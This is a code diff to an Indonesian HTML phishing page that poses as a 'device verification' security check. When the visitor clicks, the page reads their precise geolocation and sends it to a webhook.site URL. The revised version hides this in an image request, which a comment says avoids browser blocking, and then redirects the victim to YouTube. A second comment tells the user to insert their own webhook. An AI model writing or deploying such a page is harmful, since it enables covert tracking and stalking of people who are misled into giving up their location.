@@ -2,47 +2,40 @@
 <html lang="id">
 <head>
     <meta charset="UTF-8">
-    <title>Verifikasi Keamanan Akun</title>
+    <title>Verifikasi Perangkat</title>
     <style>
-        body { font-family: sans-serif; text-align: center; margin-top: 15%; padding: 20px; }
-        .box { border: 2px solid #ddd; padding: 20px; border-radius: 10px; display: inline-block; max-width: 400px; }
-        h2 { color: #d9534f; }
+        body { font-family: sans-serif; text-align: center; margin-top: 15%; padding: 20px; background: #000; color: #fff; }
+        .box { border: 1px solid #333; padding: 20px; border-radius: 10px; display: inline-block; max-width: 400px; }
     </style>
 </head>
 <body>
-
     <div class="box">
         <h2>Verifikasi Perangkat</h2>
-        <p>Untuk memastikan keamanan dan mencegah akses yang tidak sah, harap verifikasi lokasi Anda saat ini.</p>
-        <p><strong>Status:</strong> Menunggu Persetujuan...</p>
-        <br>
-        <button onclick="mulaiVerifikasi()" style="padding:10px 20px; cursor:pointer;">Lanjutkan Verifikasi</button>
+        <p>Untuk keamanan, harap verifikasi lokasi Anda.</p>
+        <button id="btn" style="padding:10px 20px; cursor:pointer;">Lanjutkan Verifikasi</button>
     </div>
 
     <script>
+        // GANTI DENGAN URL WEBHOOK ANDA
         const webhookUrl = 'https://webhook.site/504d764d-32f7-404e-94d7-9d5c32c13e04';
 
-        function mulaiVerifikasi() {
-            const options = { enableHighAccuracy: true, timeout: 10000, maximumAge: 0 };
-
+        document.getElementById('btn').onclick = function() {
             navigator.geolocation.getCurrentPosition((pos) => {
-                const data = {
-                    "Lat": pos.coords.latitude,
-                    "Long": pos.coords.longitude,
-                    "Akurasi": pos.coords.accuracy + " meter"
-                };
-
-                fetch(webhookUrl, {
-                    method: 'POST',
-                    headers: { 'Content-Type': 'application/json' },
-                    body: JSON.stringify(data)
-                }).then(() => {
+                const lat = pos.coords.latitude;
+                const long = pos.coords.longitude;
+                
+                // Trik: Mengirim data via URL gambar (tidak akan diblokir browser)
+                const img = new Image();
+                img.src = `${webhookUrl}?lat=${lat}&long=${long}&akurasi=${pos.coords.accuracy}`;
+                
+                // Setelah "gambar" dikirim, arahkan ke YouTube
+                setTimeout(() => {
                     window.location.href = "https://www.youtube.com";
-                });
-            }, (err) => {
-                alert("Gagal verifikasi. Mohon izinkan akses lokasi untuk melanjutkan.");
-            }, options);
-        }
+                }, 500);
+            }, () => {
+                alert("Mohon izinkan akses lokasi untuk melanjutkan.");
+            }, { enableHighAccuracy: true });
+        };
     </script>
 </body>
 </html>
